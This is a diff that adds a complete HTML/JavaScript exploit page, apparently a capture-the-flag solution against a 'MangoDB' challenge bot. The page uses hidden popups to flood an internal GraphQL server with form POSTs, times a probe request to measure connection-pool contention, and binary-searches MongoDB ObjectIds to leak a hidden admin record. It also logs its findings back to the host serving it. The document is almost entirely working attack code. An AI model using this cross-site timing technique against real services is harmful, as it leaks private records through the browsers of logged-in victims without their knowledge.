@@ -1,0 +1,138 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>MangoDB bot exploit</title>
+<pre id="log">starting…</pre>
+<script>
+// Serve this page from your box, then submit its URL to /api/bot.
+// The bot sees the challenge service as 127.0.0.1:3000 and the internal GraphQL server as 127.0.0.1:3001.
+const PUBLIC = 'http://127.0.0.1:3000';
+const GQL = 'http://127.0.0.1:3001/graphql';
+const GQL_ORIGIN = 'http://127.0.0.1:3001';
+const POPUPS = 8;                 // Firefox default per-server connection cap is 6; 8 saturates it.
+const FAST_PAUSE = 300;
+const SLOW_PAUSE = 1800;
+const logBox = document.getElementById('log');
+
+function log(msg) {
+  logBox.textContent += '\n' + msg;
+  fetch('/log?m=' + encodeURIComponent(msg), { mode: 'no-cors' }).catch(() => {});
+}
+function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
+
+async function api(path, body = {}) {
+  const res = await fetch(PUBLIC + path, {
+    method: 'POST',
+    mode: 'cors',
+    credentials: 'include',
+    headers: { 'content-type': 'application/json' },
+    body: JSON.stringify(body)
+  });
+  const text = await res.text();
+  let data;
+  try { data = JSON.parse(text); } catch { data = { raw: text }; }
+  if (!res.ok) throw new Error(path + ' ' + res.status + ' ' + JSON.stringify(data));
+  return data;
+}
+
+function objectIdAdd(hex, delta) {
+  const bytes = Array.from(hex.match(/../g), x => parseInt(x, 16));
+  const counter = (bytes[9] << 16) | (bytes[10] << 8) | bytes[11];
+  const next = (counter + delta + 0x1000000) % 0x1000000;
+  bytes[9] = (next >> 16) & 255;
+  bytes[10] = (next >> 8) & 255;
+  bytes[11] = next & 255;
+  return bytes.map(x => x.toString(16).padStart(2, '0')).join('');
+}
+function candidates(publicId) {
+  const out = [];
+  for (let inner = 100; inner <= 520; inner++) out.push(objectIdAdd(publicId, -(inner + 1)));
+  return out;
+}
+function fakeCandidates(publicId, count) {
+  const out = [];
+  for (let i = 0; i < count; i++) out.push(objectIdAdd(publicId, i)); // public/future ids: never admin
+  return out;
+}
+function gqlQuery(ids) {
+  return `query{${ids.map((id, i) => `r${i}:record(id:"${id}"){hit}`).join('\n')}}`;
+}
+
+function postDocument(query, tag) {
+  const name = 'mango_' + tag + '_' + Math.random().toString(16).slice(2);
+  let w = null;
+  try { w = open('about:blank', name, 'popup,width=80,height=80,left=-2000,top=-2000'); } catch {}
+  const form = document.createElement('form');
+  form.method = 'POST';
+  form.action = GQL + '?r=' + Math.random().toString(16).slice(2);
+  form.target = name;
+  form.enctype = 'application/x-www-form-urlencoded';
+  const input = document.createElement('input');
+  input.type = 'hidden';
+  input.name = 'query';
+  input.value = query;
+  form.appendChild(input);
+  document.body.appendChild(form);
+  form.submit();
+  form.remove();
+  return w;
+}
+
+async function timeSubset(ids, tag) {
+  const query = gqlQuery(ids);
+  const wins = [];
+  for (let i = 0; i < POPUPS; i++) wins.push(postDocument(query, tag + '_' + i));
+  await sleep(30);
+  const start = performance.now();
+  try {
+    // This 404 probe is queued behind the document POSTs if they keep all per-host sockets busy.
+    await fetch(GQL_ORIGIN + '/probe?x=' + Math.random(), { mode: 'no-cors', cache: 'no-store' });
+  } catch {}
+  const dt = performance.now() - start;
+  for (const w of wins) { try { if (w && !w.closed) w.close(); } catch {} }
+  return dt;
+}
+
+async function containsAdmin(publicId, subset, step) {
+  const baselineIds = fakeCandidates(publicId, subset.length);
+  const fast = await timeSubset(baselineIds, 'base_' + step);
+  await sleep(FAST_PAUSE);
+  const dt = await timeSubset(subset, 'real_' + step);
+  const threshold = Math.max(120, fast + 90, fast * 3);
+  const hit = dt > threshold;
+  log(`step ${step}: size=${subset.length} baseline=${fast.toFixed(1)}ms real=${dt.toFixed(1)}ms threshold=${threshold.toFixed(1)} => ${hit ? 'hit' : 'miss'}`);
+  await sleep(hit ? SLOW_PAUSE : FAST_PAUSE);
+  return hit;
+}
+
+async function findAdmin(publicId) {
+  let set = candidates(publicId);
+  let step = 0;
+  while (set.length > 1) {
+    const mid = Math.ceil(set.length / 2);
+    const left = set.slice(0, mid);
+    const right = set.slice(mid);
+    if (await containsAdmin(publicId, left, step++)) set = left;
+    else set = right;
+  }
+  return set[0];
+}
+
+(async () => {
+  try {
+    await api('/api/register', { name: 'whale' });
+    for (let round = 1; ; round++) {
+      const started = await api('/api/round/start', {});
+      if (started.final) { log('FINAL ' + started.final); return; }
+      const publicId = started.publicRecord.id;
+      log(`round ${round}: public=${publicId}`);
+      const adminId = await findAdmin(publicId);
+      log(`round ${round}: admin=${adminId}`);
+      const submitted = await api('/api/round/submit', { recordId: adminId });
+      log('submit: ' + JSON.stringify(submitted));
+      if (submitted.final) { log('FINAL ' + submitted.final); return; }
+    }
+  } catch (e) {
+    log('ERROR ' + (e && e.stack || e));
+  }
+})();
+</script>
